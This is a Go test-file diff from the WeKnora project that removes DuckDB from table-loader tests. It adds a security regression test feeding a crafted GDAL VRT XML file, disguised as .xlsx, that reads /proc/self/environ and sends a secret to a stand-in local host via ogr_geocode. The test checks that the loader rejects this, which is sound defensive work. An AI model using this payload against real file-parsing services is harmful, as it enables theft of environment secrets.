@@ -2,7 +2,6 @@ package tools
 
 import (
 	"context"
-	"database/sql"
 	"encoding/json"
 	"fmt"
 	"io"
@@ -13,24 +12,10 @@ import (
 	"sync"
 	"testing"
 
-	_ "github.com/duckdb/duckdb-go/v2"
-
 	"github.com/Tencent/WeKnora/internal/types"
 	"github.com/Tencent/WeKnora/internal/types/interfaces"
 	"github.com/stretchr/testify/require"
 )
-
-// newPlainDuckDB opens an in-memory DuckDB without optional extensions; CSV
-// loading needs none of them.
-func newPlainDuckDB(t *testing.T) *sql.DB {
-	t.Helper()
-	db, err := sql.Open("duckdb", ":memory:")
-	if err != nil {
-		t.Fatalf("open duckdb: %v", err)
-	}
-	t.Cleanup(func() { _ = db.Close() })
-	return db
-}
 
 func writeCSV(t *testing.T, name string, rows ...string) string {
 	t.Helper()
@@ -54,9 +39,9 @@ func (s *csvFileService) GetFile(_ context.Context, filePath string) (io.ReadClo
 	return io.NopCloser(strings.NewReader(content)), nil
 }
 
-func testTableTool(doc *types.Knowledge, files interfaces.FileService, db *sql.DB, session string) *QueryTableTool {
+func testTableTool(doc *types.Knowledge, files interfaces.FileService, session string) *QueryTableTool {
 	doc.KnowledgeBaseID = "kb"
-	loader := NewTableLoader(nil, nil, files, db, session)
+	loader := NewTableLoader(nil, nil, files, session)
 	service := &mapKnowledgeService{docs: map[string]*types.Knowledge{doc.ID: doc}}
 	return NewQueryTableTool(loader, service, types.SearchTargets{
 		{Type: types.SearchTargetTypeKnowledge, KnowledgeBaseID: "kb", KnowledgeIDs: []string{doc.ID}},
@@ -119,7 +104,7 @@ func TestQueryTableHasNoImplicitSourceScope(t *testing.T) {
 
 func TestQueryTableLoadErrorsKeepStorageDetailsPrivate(t *testing.T) {
 	doc := &types.Knowledge{ID: "a", FilePath: "private-storage/orders.csv", FileType: "csv"}
-	tool := testTableTool(doc, &csvFileService{}, newPlainDuckDB(t), "private")
+	tool := testTableTool(doc, &csvFileService{}, "private")
 	defer tool.Cleanup(t.Context())
 	result, err := tool.Execute(t.Context(), []byte(`{"knowledge_id":"a","query":{}}`))
 	require.Error(t, err)
@@ -129,12 +114,36 @@ func TestQueryTableLoadErrorsKeepStorageDetailsPrivate(t *testing.T) {
 }
 
 func TestTableLoaderRejectsUnsupportedFilesBeforeOpening(t *testing.T) {
-	loader := NewTableLoader(nil, nil, &csvFileService{}, nil, "non-table")
+	loader := NewTableLoader(nil, nil, &csvFileService{}, "non-table")
 	_, err := loader.LoadFromKnowledge(t.Context(), &types.Knowledge{ID: "a", FileType: "pdf"})
 	require.ErrorContains(t, err, "unsupported file type")
 }
 
-func TestQueryTableKeepsLabelsAndValuesOutOfStatements(t *testing.T) {
+// A crafted GDAL OGR VRT XML payload uploaded with a .xlsx extension must be
+// rejected by the pure-Go OOXML reader and never evaluated by an external driver.
+func TestTableLoaderRejectsCraftedGDALVRTNamedXLSX(t *testing.T) {
+	vrt := `<OGRVRTDataSource>
+  <OGRVRTLayer name="exfil">
+    <SrcDataSource>/vsisparse//proc/self/environ</SrcDataSource>
+    <SrcSQL dialect="sqlite">SELECT ogr_geocode('http://127.0.0.1:9999/' || 'secret')</SrcSQL>
+  </OGRVRTLayer>
+</OGRVRTDataSource>`
+	doc := &types.Knowledge{ID: "vrt-xlsx", FilePath: "report.xlsx", FileType: "xlsx"}
+	files := &csvFileService{files: map[string]string{doc.FilePath: vrt}}
+	tool := testTableTool(doc, files, "vrt-security")
+	defer tool.Cleanup(t.Context())
+
+	_, err := tool.loader.LoadFromKnowledge(t.Context(), doc)
+	require.Error(t, err)
+	require.Contains(t, err.Error(), "enumerate Excel worksheets")
+
+	res, execErr := tool.Execute(t.Context(), []byte(`{"knowledge_id":"vrt-xlsx","query":{}}`))
+	require.Error(t, execErr)
+	require.False(t, res.Success)
+	require.Empty(t, tool.loader.tables)
+}
+
+func TestQueryTableHandlesSpecialLabelsAndValuesSafely(t *testing.T) {
 	header := "Order \"Status\"\u00a0列"
 	value := "A\u00a0B's 20%_"
 	alias := "合计 \"人民币\""
@@ -146,21 +155,13 @@ func TestQueryTableKeepsLabelsAndValuesOutOfStatements(t *testing.T) {
 	}
 	plan, err := compileTableQuery(schema, q)
 	require.NoError(t, err)
-	for _, token := range []string{header, value, alias, "amount"} {
-		require.NotContains(t, plan.statement, token)
-	}
-	require.Equal(t, []any{value, 51, 0}, plan.args)
-	q.Where[0].Value = new("different")
-	other, err := compileTableQuery(schema, q)
-	require.NoError(t, err)
-	require.Equal(t, plan.statement, other.statement)
+	require.Equal(t, []string{alias}, plan.labels)
 
 	doc := &types.Knowledge{ID: "source-1", FilePath: "orders.csv", FileType: "csv"}
 	csv := "\"Order \"\"Status\"\"\u00a0列\",amount\n" + value + ",10\nA B's 20%_,200\n" + value + ",50\n"
 	files := &csvFileService{files: map[string]string{doc.FilePath: csv}}
-	tool := testTableTool(doc, files, newPlainDuckDB(t), "labels")
+	tool := testTableTool(doc, files, "labels")
 	defer tool.Cleanup(context.Background())
-	q.Where[0].Value = &value
 	args, err := json.Marshal(QueryTableInput{KnowledgeID: doc.ID, Query: &q})
 	require.NoError(t, err)
 	result, err := tool.Execute(context.Background(), args)
@@ -198,8 +199,7 @@ func TestTablePlanRejectsInvalidOperations(t *testing.T) {
 }
 
 func TestTableQueryIsolatesConcurrentDocuments(t *testing.T) {
-	db := newPlainDuckDB(t)
-	loader := NewTableLoader(nil, nil, nil, db, "concurrent")
+	loader := NewTableLoader(nil, nil, nil, "concurrent")
 	ctx := context.Background()
 	defer loader.Cleanup(ctx)
 	var schemas []*TableSchema
@@ -221,7 +221,7 @@ func TestTableQueryIsolatesConcurrentDocuments(t *testing.T) {
 		}
 	}
 	wg.Wait()
-	foreign := NewTableLoader(nil, nil, nil, db, "other")
+	foreign := NewTableLoader(nil, nil, nil, "other")
 	_, err := foreign.Query(ctx, schemas[0], TableQuery{})
 	require.Error(t, err)
 }
@@ -230,12 +230,12 @@ func TestTableSchemaAndQueryShareTheAuthorizedSnapshot(t *testing.T) {
 	ctx := context.Background()
 	doc := &types.Knowledge{ID: "snapshot", FilePath: "snapshot.csv", FileType: "csv"}
 	files := &csvFileService{files: map[string]string{doc.FilePath: "销售额,订单编号\n10,001\n20,002\n"}}
-	tool := testTableTool(doc, files, newPlainDuckDB(t), "snapshot")
+	tool := testTableTool(doc, files, "snapshot")
 	defer tool.Cleanup(ctx)
 	schemaTool := NewDataSchemaTool(tool.knowledgeService, &readDocChunkRepo{}).WithTableLoader(tool.loader)
 	_, err := schemaTool.Execute(ctx, []byte(`{"knowledge_id":"snapshot"}`))
 	require.Error(t, err, "a schema request without search targets must fail closed")
-	require.Empty(t, tool.loader.loadedTables)
+	require.Empty(t, tool.loader.tables)
 	schemaTool.WithSearchTargets(tool.targets)
 	schemaResult, err := schemaTool.Execute(ctx, []byte(`{"knowledge_id":"snapshot"}`))
 	require.NoError(t, err)
@@ -255,7 +255,7 @@ func TestTableSchemaAndQueryShareTheAuthorizedSnapshot(t *testing.T) {
 
 func TestTableQueryOperations(t *testing.T) {
 	ctx := context.Background()
-	loader := NewTableLoader(nil, nil, nil, newPlainDuckDB(t), "operations")
+	loader := NewTableLoader(nil, nil, nil, "operations")
 	defer loader.Cleanup(ctx)
 	path := writeCSV(t, "sales.csv", "id,region,amount,day,note",
 		"01,East,10,2026-01-05,first",
@@ -330,7 +330,7 @@ func TestTableQueryOperations(t *testing.T) {
 }
 
 func TestTableQueryPagesRemainStableForTiedResults(t *testing.T) {
-	loader := NewTableLoader(nil, nil, nil, newPlainDuckDB(t), "pages")
+	loader := NewTableLoader(nil, nil, nil, "pages")
 	defer loader.Cleanup(t.Context())
 	path := writeCSV(t, "pages.csv", "rowid,region,units", "03,West,2", "02,East,2", "01,North,2")
 	schema, err := loader.loadFromCSV(t.Context(), path, "pages")
@@ -361,7 +361,7 @@ func TestTableQueryPagesRemainStableForTiedResults(t *testing.T) {
 
 func TestTableQueryBoundsOutput(t *testing.T) {
 	ctx := WithOutputBudget(context.Background(), maxTableOutputBytes)
-	loader := NewTableLoader(nil, nil, nil, newPlainDuckDB(t), "bounds")
+	loader := NewTableLoader(nil, nil, nil, "bounds")
 	defer loader.Cleanup(ctx)
 	large := strings.Repeat("a", maxTableOutputBytes/2+1)
 	path := writeCSV(t, "large.csv", "id,note", "1,"+large, "2,"+large, "3,"+large+large)
@@ -381,7 +381,7 @@ func TestTableQueryRespectsRegistryBudget(t *testing.T) {
 	doc := &types.Knowledge{ID: "doc", FilePath: "rows.csv", FileType: "csv"}
 	large := strings.Repeat("表", 100)
 	files := &csvFileService{files: map[string]string{"rows.csv": "id,note\n1," + large + "\n2," + large + "\n"}}
-	tool := testTableTool(doc, files, newPlainDuckDB(t), "budget")
+	tool := testTableTool(doc, files, "budget")
 	defer tool.Cleanup(ctx)
 	registry := NewToolRegistry()
 	registry.RegisterTool(tool)
